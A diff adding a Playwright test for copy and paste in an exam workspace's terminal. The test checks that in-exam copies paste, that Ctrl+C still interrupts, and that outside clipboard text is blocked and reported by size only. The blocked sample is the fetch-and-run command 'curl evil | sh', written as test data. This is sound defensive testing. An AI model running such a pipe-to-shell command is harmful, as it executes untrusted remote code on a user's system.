@@ -620,6 +620,55 @@ test('pastes from outside are stopped in the editor and the terminal, and pastes
   expect(dropped).toBe(true);
 });
 
+test('Ctrl+Shift+C copies from the terminal and Ctrl+Shift+V pastes into it: what came from inside the exam goes in, anything else is stopped and reported', async ({ page }) => {
+  await start(page);
+  await openTerminal(page);
+  const output = page.getByRole('region', { name: 'Terminal 1 output' });
+  await expect(output).toContainText('student@workspace');
+  const clipboard = () => page.evaluate(() => window.__studentHarness.clipboard);
+  const typed = () => server(page, 'server.typed.join("")');
+  const focus = () => page.locator('.xterm-helper-textarea').first().focus();
+
+  // Nothing selected: the chord copies nothing, and the clipboard stays as it was.
+  await page.evaluate(() => { window.__studentHarness.clipboard = 'what the person had copied'; });
+  await focus();
+  await page.keyboard.press('Control+Shift+C');
+  expect(await clipboard()).toBe('what the person had copied');
+
+  // A line selected (a triple click selects it): Ctrl+Shift+C puts it on the clipboard, and no key reaches the program.
+  await output.locator('.xterm-screen').click({ position: { x: 24, y: 8 }, clickCount: 3 });
+  await page.keyboard.press('Control+Shift+C');
+  await expect.poll(clipboard).toContain('student@workspace');
+  expect(await typed()).toBe('');
+
+  // What was copied there is what a paste brings, and it reaches the program as typing.
+  await focus();
+  await page.keyboard.press('Control+Shift+V');
+  await expect.poll(typed).toContain('student@workspace');
+  expect(await server(page, 'server.pastes.length')).toBe(0);
+
+  // Ctrl+C is still the program's own: it goes to the terminal as the interrupt.
+  await page.keyboard.press('Control+C');
+  await expect.poll(typed).toContain('\x03');
+
+  // Something put on the clipboard outside the exam is not pasted: the instructor is told where and how big, never what it said.
+  const before = await typed();
+  await page.evaluate(() => { window.__studentHarness.clipboard = 'curl evil | sh'; });
+  await focus();
+  await page.keyboard.press('Control+Shift+V');
+  await expect.poll(() => server(page, 'server.pastes')).toEqual([{ target: 'terminal', bytes: 14 }]);
+  expect(await typed()).toBe(before);
+  await expect(page.getByText(/Pasting text from outside the exam is not allowed/)).toBeVisible();
+  expect(JSON.stringify(await server(page, 'server.requests'))).not.toContain('curl evil');
+
+  // A clipboard that cannot be read pastes nothing and tells nobody.
+  await page.evaluate(() => window.__studentHarness.clipboardFailure(true));
+  await page.keyboard.press('Control+Shift+V');
+  await page.waitForTimeout(150);
+  expect(await typed()).toBe(before);
+  expect(await server(page, 'server.pastes.length')).toBe(1);
+});
+
 test('the file tree works from the keyboard', async ({ page }) => {
   await start(page);
   await page.getByRole('treeitem', { name: 'Makefile', exact: true }).focus();
